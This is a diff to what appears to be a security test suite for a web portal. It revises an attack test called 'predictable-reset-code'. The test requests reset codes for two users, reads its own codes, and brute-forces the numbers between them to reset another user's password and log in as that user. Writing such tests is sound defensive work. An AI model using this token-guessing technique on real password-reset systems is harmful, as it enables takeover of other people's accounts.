@@ -135,11 +135,12 @@ def _(portal):
 @attack("predictable-reset-code")
 def _(portal):
     ana = visitor(portal, "ana")
-    ana.post("/forgot", name="ana")
-    ana.post("/forgot", name="carla")
-    own = re.search(r"code is ([^<\s]+)", ana.get("/mail")[2])[1]
-    if own.isdigit():
-        for number in range(int(own) + 1, int(own) + 100):
+    # The code of carla was made between two codes of ana. A code that counts, or follows a clock, is between them too.
+    for name in ("ana", "carla", "ana"):
+        ana.post("/forgot", name=name)
+    own = [int(code) for code in re.findall(r"code is (\d+)(?=[<\s])", ana.get("/mail")[2])]
+    if own:
+        for number in range(min(own) + 1, min(max(own), min(own) + 2000)):
             if Browser(portal).post("/reset", code=number, password="a password that ana chose")[0] == 200:
                 break
     return Browser(portal).log_in("carla", "a password that ana chose")
